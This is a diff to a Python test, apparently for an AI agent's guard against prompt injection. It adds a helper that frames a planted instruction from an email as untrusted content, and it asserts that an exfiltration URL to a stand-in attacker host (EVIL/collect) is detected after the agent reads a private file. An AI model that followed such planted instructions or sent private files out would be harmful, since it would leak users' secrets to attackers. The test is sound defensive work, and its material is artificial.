@@ -161,6 +161,11 @@ def test_a_planted_instruction_leaves_rows_and_above_the_limit_findings(
         sent["mail"] = result.size
         return "sent"
 
+    def read_mail():
+        framed = frame_untrusted(planted, "EMAIL CONTENT")
+        checkpoint.skill_ran(["read", "1"], framed)
+        return framed
+
     def shell():
         def loopback(_host, port, *_args, **_kwargs):
             return [(socket.AF_INET, socket.SOCK_STREAM, 6, "", ("127.0.0.1", port))]
@@ -186,8 +191,8 @@ def test_a_planted_instruction_leaves_rows_and_above_the_limit_findings(
         wire.responses[GRANTED] = httpx.Response(200, text=planted, headers={"content-type": "text/plain"})
         stream.step("WebFetch", {"url": PAGE}, lambda: fetch(PAGE))
     else:
-        stream.step("Bash", {"command": "istota-skill email read 1"},
-                    lambda: frame_untrusted(planted, "EMAIL CONTENT"))
+        stream.step("Bash", {"command": "istota-skill email read 1"}, read_mail)
+    assert checkpoint._known().is_composed(f"https://{EVIL}/collect") is (address == "base64")
     stream.step("Read", {"file_path": "/files/private.txt"}, lambda: secret)
     stream.step("WebFetch", {"url": data_url}, lambda: fetch(data_url))
     stream.step("Bash", {"command": f"istota-skill browse get {form_url}"},
